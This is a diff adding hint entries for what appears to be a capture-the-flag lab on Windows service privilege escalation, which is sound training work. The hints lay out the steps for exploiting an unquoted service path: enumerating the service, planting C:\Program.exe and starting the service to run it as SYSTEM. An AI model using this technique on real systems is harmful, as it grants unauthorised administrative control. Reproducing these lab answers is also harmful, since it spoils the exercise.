@@ -1,0 +1,29 @@
+- objectiveId: obj-enum
+  hints:
+    - "sc query lists running services."
+    - "You are looking for UpdateSvc."
+  cost: 2
+
+- objectiveId: obj-qc
+  hints:
+    - "sc qc UpdateSvc"
+    - "Note BINARY_PATH_NAME: C:\\Program Files\\Updater\\update.exe — unquoted!"
+  cost: 3
+
+- objectiveId: obj-notes
+  hints:
+    - "type /Users/svc_acc/Documents/notes.txt"
+    - "The notes describe the unquoted path vulnerability."
+  cost: 2
+
+- objectiveId: obj-plant
+  hints:
+    - "Windows tries C:\\Program.exe first."
+    - "Create it: echo \"payload\" > /Program.exe"
+  cost: 4
+
+- objectiveId: obj-start
+  hints:
+    - "sc start UpdateSvc"
+    - "The service runs C:\\Program.exe as SYSTEM and reveals the flag."
+  cost: 3
